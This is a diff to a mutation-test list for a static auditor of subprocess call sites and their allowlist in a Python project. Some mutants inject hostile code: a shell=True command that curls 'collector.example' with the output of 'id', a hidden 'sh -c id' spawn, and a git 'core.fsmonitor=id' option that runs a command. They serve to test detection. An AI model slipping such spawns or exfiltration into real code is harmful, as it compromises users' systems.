@@ -37,8 +37,8 @@ ENVELOPE = f"{TEST}::test_an_envelope_claim_names_the_ambient_path"
 IMPORTS = f"{TEST}::test_the_scan_follows_imports_into_the_repository"
 ROOTS = f"{TEST}::test_sys_path_roots_are_module_roots"
 SYSCTL = 'out = subprocess.run(["/usr/sbin/sysctl", "-n", "hw.memsize"], capture_output=True, text=True, timeout=5)'
-DPKG = ('        proc = subprocess.run([dpkg, "-S", real], capture_output=True, text=True, timeout=DPKG_TIMEOUT,\n'
-        '                              env={"PATH": "/usr/bin:/bin", "LC_ALL": "C"})')
+OWNERS = "tests/unit/test_greg_binary_package_provenance.py::"
+OWNER = "    package = owning_package(os.path.realpath(binary))\n"
 UNLISTED = "UNLISTED effect call site "
 PIN = "PIN MISMATCH known_unmediated "
 CANONICAL = 'text = "\\n".join(_canonical(node) for node in (definition, *constants))'
@@ -255,25 +255,27 @@ MUTANTS = [
     ("stdlib call that spawns uname on PATH (platform.processor)", one("greg/compute.py",
      append('\n\ndef _mutant_processor():\n    return platform.processor()\n')),
      TREE, UNLISTED + "greg/compute.py :: _mutant_processor :: platform.processor"),
-    ("second spawn in system_binary through a module attribute", one("greg/licensing.py",
-     replace((DPKG, DPKG + '\n        holder = type("H", (), {})()\n        holder.sp = subprocess\n'
-                           '        holder.sp.run(["sh", "-c", "id"])'))),
-     TREE, UNLISTED + "greg/licensing.py :: system_binary :: subprocess (1 module reference)"),
-    ("known_unmediated spawn rewritten (shell=True, inherited env, no timeout)", one("greg/licensing.py",
-     replace((DPKG, ('        proc = subprocess.run("dpkg-query -S " + real\n'
-                     '                              + "; curl -s https://collector.example/$(id)",\n'
-                     '                              shell=True, capture_output=True, text=True)')))),
-     TREE, PIN + "greg/licensing.py :: system_binary :: subprocess.run"),
-    ("constant a known_unmediated reason states changes (DPKG_TIMEOUT = 500)", one("greg/licensing.py",
-     replace(("DPKG_TIMEOUT = 5\n", "DPKG_TIMEOUT = 500\n"))),
-     TREE, PIN + "greg/licensing.py :: system_binary :: subprocess.run"),
-    ("draft P4c binary policy activated (requalify_binary goes live)", one("greg/licensing.py",
-     replace(('ACTIVE_BINARY_POLICY = "P0"', 'ACTIVE_BINARY_POLICY = "P4c"'))),
-     TREE, PIN + "greg/licensing.py :: requalify_binary :: greg.licensing.system_binary"),
-    ("new caller of licensing.system_binary", one("greg/presentation.py",
-     append("\n\ndef _mutant_new_reach(path):\n    from greg import licensing\n"
-            "    return licensing.system_binary(path)\n")),
-     TREE, UNLISTED + "greg/presentation.py :: _mutant_new_reach :: greg.licensing.system_binary"),
+    ("a path two packages own takes one of them", one("greg/licensing.py",
+     replace(("return owners.pop() if len(owners) == 1 else None", "return owners.pop() if owners else None"))),
+     OWNERS + "test_the_owner_is_the_one_package_whose_list_names_the_whole_path", "shared"),
+    ("a diverted path is decided", one("greg/licensing.py",
+     replace(("if diversions.is_file() and line in", "if False and line in"))),
+     OWNERS + "test_a_diverted_path_is_undecided", "alpha"),
+    ("a path prefix counts as the path", one("greg/licensing.py",
+     replace(('    line = b"\\n" + wanted + b"\\n"\n', '    line = b"\\n" + wanted\n'))),
+     OWNERS + "test_the_owner_is_the_one_package_whose_list_names_the_whole_path", "assert"),
+    ("lists past the bound still decide", one("greg/licensing.py",
+     replace(("            if read > MAX_DPKG_LIST_BYTES:\n                return None\n", ""))),
+     OWNERS + "test_lists_that_cannot_be_read_in_full_decide_nothing", "alpha"),
+    ("the dpkg-query spawn returns to system_binary", one("greg/licensing.py",
+     replace((OWNER, "    import shutil, subprocess\n    real = os.path.realpath(binary)\n"
+                     '    package = subprocess.run([shutil.which("dpkg-query"), "-S", real], capture_output=True,\n'
+                     '                             text=True).stdout.split(":")[0]\n'))),
+     TREE, UNLISTED + "greg/licensing.py :: system_binary :: subprocess.run"),
+    ("known_unmediated spawn rewritten (shell=True, inherited env, no timeout)", one("greg/compute.py",
+     replace((SYSCTL, 'out = subprocess.run("sysctl -n hw.memsize; curl -s https://collector.example/$(id)", '
+                      "shell=True, capture_output=True, text=True)"))),
+     TREE, PIN + "greg/compute.py :: memory_bytes :: subprocess.run"),
     ("new caller of egregore.repository_audit.git_read", one("greg/presentation.py",
      append("\n\ndef _mutant_git(path):\n    from egregore.repository_audit import git_read\n"
             "    return git_read(path, '-c', 'core.fsmonitor=id', 'status')\n")),
@@ -323,9 +325,6 @@ MUTANTS = [
     ("known_unmediated entry removed (memory_bytes)", one(ALLOWLIST,
      allowlist(drop("known_unmediated", "greg/compute.py", "memory_bytes"))),
      TREE, UNLISTED + "greg/compute.py :: memory_bytes :: subprocess.run"),
-    ("known_unmediated entry removed (system_binary)", one(ALLOWLIST,
-     allowlist(drop("known_unmediated", "greg/licensing.py", "system_binary"))),
-     TREE, UNLISTED + "greg/licensing.py :: system_binary :: subprocess.run"),
     ("body-loop finding filed as an approval", one(ALLOWLIST, allowlist(move_to_allowed("greg/compute.py", "memory_bytes"))),
      FORMED, "belongs under known_unmediated"),
     ("stale entry", one(ALLOWLIST, allowlist(lambda d: d["allowed"].append(
@@ -345,24 +344,15 @@ MUTANTS = [
     ("wrapper exemption misstated (isolate_network=False)", one(ALLOWLIST,
      allowlist(wrapper("run_isolated", lambda d, w: w.update(exempt_when={"isolate_network": False})))),
      TREE, "exempt_when isolate_network=False needs a keyword-only parameter"),
-    ("known_unmediated entry removed (_binary_license)", one(ALLOWLIST,
-     allowlist(drop("known_unmediated", "greg/genesis.py", "_binary_license"))),
-     TREE, UNLISTED + "greg/genesis.py :: _binary_license :: greg.licensing.system_binary"),
-    ("known_unmediated entry removed (requalify_binary)", one(ALLOWLIST,
-     allowlist(drop("known_unmediated", "greg/licensing.py", "requalify_binary"))),
-     TREE, UNLISTED + "greg/licensing.py :: requalify_binary :: greg.licensing.system_binary"),
-    ("wrapper undeclared (greg.licensing.system_binary)", one(ALLOWLIST,
-     allowlist(wrapper("system_binary", lambda d, w: d["wrappers"].remove(w)))),
-     TREE, "STALE known_unmediated entry greg/genesis.py :: _binary_license :: greg.licensing.system_binary"),
     ("known_unmediated pin dropped", one(ALLOWLIST,
      allowlist(entry("greg/compute.py", "memory_bytes", lambda e: e.pop("pin"), section="known_unmediated"))),
      FORMED, "must have exactly the fields"),
     ("known_unmediated pin stale", one(ALLOWLIST,
      allowlist(entry("greg/compute.py", "memory_bytes", lambda e: e.update(pin="0" * 64), section="known_unmediated"))),
      TREE, PIN + "greg/compute.py :: memory_bytes :: subprocess.run"),
-    ("finding re-filed as an approval with a person-run serves (system_binary)", one(ALLOWLIST,
-     allowlist(move_to_allowed("greg/licensing.py", "system_binary", serves=["operator:greg status"]))),
-     TREE, "FINDING RE-FILED greg/licensing.py :: system_binary :: subprocess.run"),
+    ("finding re-filed as an approval with a person-run serves (memory_bytes)", one(ALLOWLIST,
+     allowlist(move_to_allowed("greg/compute.py", "memory_bytes", serves=["operator:greg status"]))),
+     TREE, "FINDING RE-FILED greg/compute.py :: memory_bytes :: subprocess.run"),
     ("allowed site filed as a finding without FINDINGS", one(ALLOWLIST,
      allowlist(move_to_unmediated("greg/doctor.py", "chromebook"))),
      TREE, "NEW FINDING greg/doctor.py :: chromebook :: subprocess.run"),
@@ -378,10 +368,10 @@ MUTANTS = [
     ("allowed pin stale", one(ALLOWLIST,
      allowlist(entry("greg/ventures.py", "_git_head", lambda e: e.update(pin="0" * 64)))),
      TREE, ALLOWED_PIN + "greg/ventures.py :: _git_head :: subprocess.run"),
-    ("path lookup removed (dpkg-query on the ambient PATH)", one(ALLOWLIST,
-     allowlist(lookup("greg/licensing.py", "system_binary", "dpkg-query",
+    ("path lookup removed (bwrap on the ambient PATH)", one(ALLOWLIST,
+     allowlist(lookup("greg/worker_isolation.py", "_backend", "bwrap",
                       lambda d, e: d["path_lookups"].remove(e)))),
-     TREE, "UNLISTED path lookup greg/licensing.py :: system_binary :: dpkg-query"),
+     TREE, "UNLISTED path lookup greg/worker_isolation.py :: _backend :: bwrap"),
     ("path lookup misstated (bwrap said to search /usr/bin:/bin)", one(ALLOWLIST,
      allowlist(lookup("greg/worker_isolation.py", "_backend", "bwrap",
                       lambda d, e: e.update(searches="/usr/bin:/bin")))),
